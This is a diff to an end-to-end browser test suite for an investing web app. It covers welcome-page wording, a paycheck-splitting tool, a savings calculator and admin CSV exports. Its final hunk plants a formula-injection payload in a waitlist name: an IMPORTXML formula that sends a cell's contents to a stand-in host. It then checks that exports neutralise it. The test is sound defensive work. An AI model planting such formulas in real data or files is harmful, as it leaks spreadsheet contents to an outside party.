@@ -78,6 +78,8 @@ async def main():
                             el.getBoundingClientRect().right <= innerWidth + 1);
                     }""", selector), (selector, width)
                     if selector == ".intro":
+                        assert "Why choose Ballastline?" in await pg.inner_text(".whyUs")
+                        assert "How is this different from other investing apps?" in await pg.inner_text(".welcomeQuestions")
                         assert await pg.evaluate("""() => {
                             if (![...document.querySelectorAll('.saveLab,.tour,.labAges')].every(el =>
                                 el.scrollWidth <= el.clientWidth+1 && el.getBoundingClientRect().right <= innerWidth+1)) return false;
@@ -87,6 +89,10 @@ async def main():
                                 && items.every(el => el.scrollWidth <= el.clientWidth+1 &&
                                     el.getBoundingClientRect().right <= innerWidth+1);
                         }"""), ("welcome features", width)
+                        intro = await pg.inner_text(".intro")
+                        assert intro.index("Just got paid?") < intro.index("Payday Split")
+                        assert all(word in intro for word in ["Set aside for taxes", "Save for slow months", "Yours to spend"])
+                        assert await pg.locator('.intro a[href="#payday"], .invitation a[href="#payday"]').all_text_contents() == ["Try it with your last payment"] * 2
                         if width in (375,390,1440):
                             await pg.locator(".intro").screenshot(path=os.path.join(HERE, f"preview_{width}_{before}.png"))
                             await pg.locator(".whyUs").screenshot(path=os.path.join(HERE, f"welcome_{width}_{before}.png"))
@@ -116,11 +122,13 @@ async def main():
         await pg.wait_for_selector('main h1:has-text("How we keep your account safe")')
         assert "Authorized staff" in await pg.inner_text("main")
         await pg.goto(B + "#welcome"); await pg.wait_for_timeout(300)
-        why = await pg.inner_text(".whyUs"); assert "You OK every move" in why and "Payday Split" in why and "free" not in why.lower(), "the welcome page should show what's different, with no 'free' claims"
+        why = await pg.inner_text(".whyUs"); assert "You can OK every trade" in why and "Payday Split" in why and "free" not in why.lower(), "the welcome page should show what's different, with no 'free' claims"
         assert await pg.evaluate("""() => problem({message: 'invalid login credentials'}).includes('reset')
             && problem({message:'failed to fetch'}).includes('Reconnect')
             && !problem({message:'raw backend message'}).includes('raw backend message')""")
         assert "Investing for uneven paychecks" in await pg.text_content(".intro h1")
+        await pg.click('.invitation [href="#payday"]')
+        assert await pg.evaluate("document.activeElement.id") == "tryPay"
         await pg.click('.intro [href="#payday"]')
         assert await pg.evaluate("document.activeElement.id") == "tryPay"
         await pg.fill("#tryPay", "1200")
@@ -154,6 +162,8 @@ async def main():
         assert "later" in await pg.inner_text("#saveBreak")
         await pg.fill("#saveAge","64")
         await pg.press("#saveCash","ArrowRight")
+        assert await pg.inner_text("#saveTotal") == "$2,550"
+        await pg.press("#saveGood","ArrowRight")
         assert await pg.inner_text("#saveTotal") == "$2,700"
         await pg.fill("#saveAge","30")
         await check_appearance(".intro")
@@ -1095,6 +1105,26 @@ async def main():
         assert "asked for a call" in await pg.inner_text("#needs") and "(555) 123-4567" in await pg.inner_text("#needs"), "Needs you should list the call request"
         wl = await pg.inner_text("#wla"); assert "future.client@example.com" in wl and "2 people" in wl and "Crew plan: Pat's Detailing <b>, 4 people, nothing yet" in wl, "Admin should list the waitlist, crews included"
         await pg.locator("#ovb").screenshot(path=os.path.join(HERE, "admin_feedback.png"))
+        # CSV downloads that hold outside text keep a formula as text: a public waitlist name or a tester's answer that starts
+        # like a formula could otherwise run when an owner opens the file in a spreadsheet
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist.push({id: 990, email: 'sneaky@example.com', name: '=IMPORTXML("https://x.example/?"&A2,"//a")', created_at: new Date().toISOString(), kind: 'person'});
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback.unshift({at: new Date().toISOString(), answers: {confusing: '@SUM(1+1)'}});
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools"); await pg.evaluate("document.querySelectorAll('#wla, #ovb').forEach(d => d.open = true)")
+        async with pg.expect_download() as dl: await pg.click("#wlcsv")
+        wcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'=IMPORTXML(' in wcsv and '"future.client@example.com"' in wcsv, "a waitlist name that looks like a formula should stay text: " + wcsv[:300]
+        async with pg.expect_download() as dl: await pg.click("#bcsv")
+        bcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'@SUM(1+1)"' in bcsv and "The chart labels were small" in bcsv, "a tester answer that looks like a formula should stay text: " + bcsv[:300]
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist = S.waitlist.filter(w => w.id !== 990);
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback = r.data.beta.feedback.filter(f => !(f.answers && f.answers.confusing === '@SUM(1+1)'));
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools")
         await at("clients")
         # legal and records: what they signed matches today's documents; a legal hold; their complete file
         await pg.wait_for_timeout(400); lg = await pg.inner_text("#clegal"); print("LEGAL:", lg[:200].replace("\n", " | "))
